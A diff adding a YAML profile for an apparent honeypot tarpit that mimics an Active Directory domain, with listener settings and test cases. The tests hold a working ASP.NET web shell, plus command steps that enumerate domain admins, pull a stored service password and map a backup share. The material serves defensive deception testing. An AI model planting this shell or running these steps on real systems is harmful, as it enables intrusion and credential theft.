@@ -1,0 +1,49 @@
+# Active Directory.
+# The persona's domain from the world store, reached from shells on its Windows hosts: directory
+# queries (net /domain, nltest), mapped shares and admin shares, winrs hops, mimikatz, Rubeus and
+# Certify answered by the core's domain engine, ntdsutil on the DC. Passwords and NT hashes are
+# issued per session, so a credential or hash taken from one session fails in every other.
+# Own-address listeners (core): SMB2 -smb-listen, Kerberos -kerberos-listen, RDP -rdp-listen (network
+# level authentication, login only) and WinRM -winrm-listen (a cmd shell for local administrators of the web host). Only passwords or NT hashes the tarpit
+# issued log on; unknown, disabled and wrong ones fail as on Windows Server 2019.
+name: active-directory
+category: attack-type
+delay:
+  base: {3: 0.5, 4: 0.6, 5: 0.7}
+  growth: {3: 0.25, 4: 0.3, 5: 0.35}
+stage_map:
+  ad.probe: 1
+  ad.discover: 3
+  ad.lateral: 4
+  ad.deep: 5
+modules:
+  - name: winrm
+    match: {listener: winrm, path_regex: '^/'}
+    trigger: ad
+    respond: {kind: winrm}
+tests:
+  - name: a script's password maps the backup share; a guessed one does not
+    requires: [upload-webshell]
+    steps:
+      - request: {path: /kyc/Upload.aspx, upload: {name: sh.ASHX, data: "<%@ WebHandler Language=\"C#\" Class=\"H\" %>\nusing System.Diagnostics;\npublic class H : System.Web.IHttpHandler { public void ProcessRequest(System.Web.HttpContext c) {\n var p = new ProcessStartInfo(\"cmd.exe\", \"/c \" + c.Request[\"c\"]); p.UseShellExecute = false; p.RedirectStandardOutput = true;\n c.Response.Write(Process.Start(p).StandardOutput.ReadToEnd()); }\n public bool IsReusable { get { return false; } } }"}}
+        capture: {shell: 'href="([^"]+sh\.ASHX)"'}
+      - request: {path: "${shell}?c=net%20group%20%22Domain%20Admins%22%20/domain"}
+        expect: {contains: [adm.n.okafor], stage: 3}
+      - request: {path: "${shell}?c=type%20C:\\Temp\\settle-export.bat"}
+        capture: {pw: 'svc_settle ([^\s]+)\r'}
+      - request: {path: "${shell}?c=net%20use%20\\\\bwp-dc01\\backups$%20/user:BWPAY\\svc_settle%20Summer2026"}
+        expect: {not_contains: ["completed successfully"]}
+      - request: {path: "${shell}?c=net%20use%20\\\\bwp-dc01\\backups$%20/user:BWPAY\\svc_settle%20${pw_q}"}
+        expect: {contains: ["completed successfully"], stage: 4}
+      - request: {path: "${shell}?c=dir%20\\\\bwp-dc01\\backups$\\settlement"}
+        expect: {contains: [settle-2026-12-12.csv]}
+      - request: {path: "${shell}?c=dir%20\\\\bwp-dc01\\c$"}
+        expect: {contains: ["Access is denied."], stage: 4}
+  - name: WinRM asks for Negotiate and answers an NTLM negotiate with a challenge
+    steps:
+      - request: {listener: winrm, method: POST, path: /wsman}
+        expect: {status: 401, header: {Www-Authenticate: Negotiate, Server: Microsoft-HTTPAPI/2.0}, stage: 1}
+      - request: {listener: winrm, method: POST, path: /wsman, header: {Authorization: "Basic YWRtaW46YWRtaW4="}}
+        expect: {status: 401}
+      - request: {listener: winrm, method: POST, path: /wsman, header: {Authorization: "Negotiate TlRMTVNTUAABAAAAB4IIogAAAAAAAAAAAAAAAAAAAAAKAGNFAAAADw=="}}
+        expect: {status: 401, header: {Www-Authenticate: "Negotiate TlRMTVNTUAACAAAA"}}
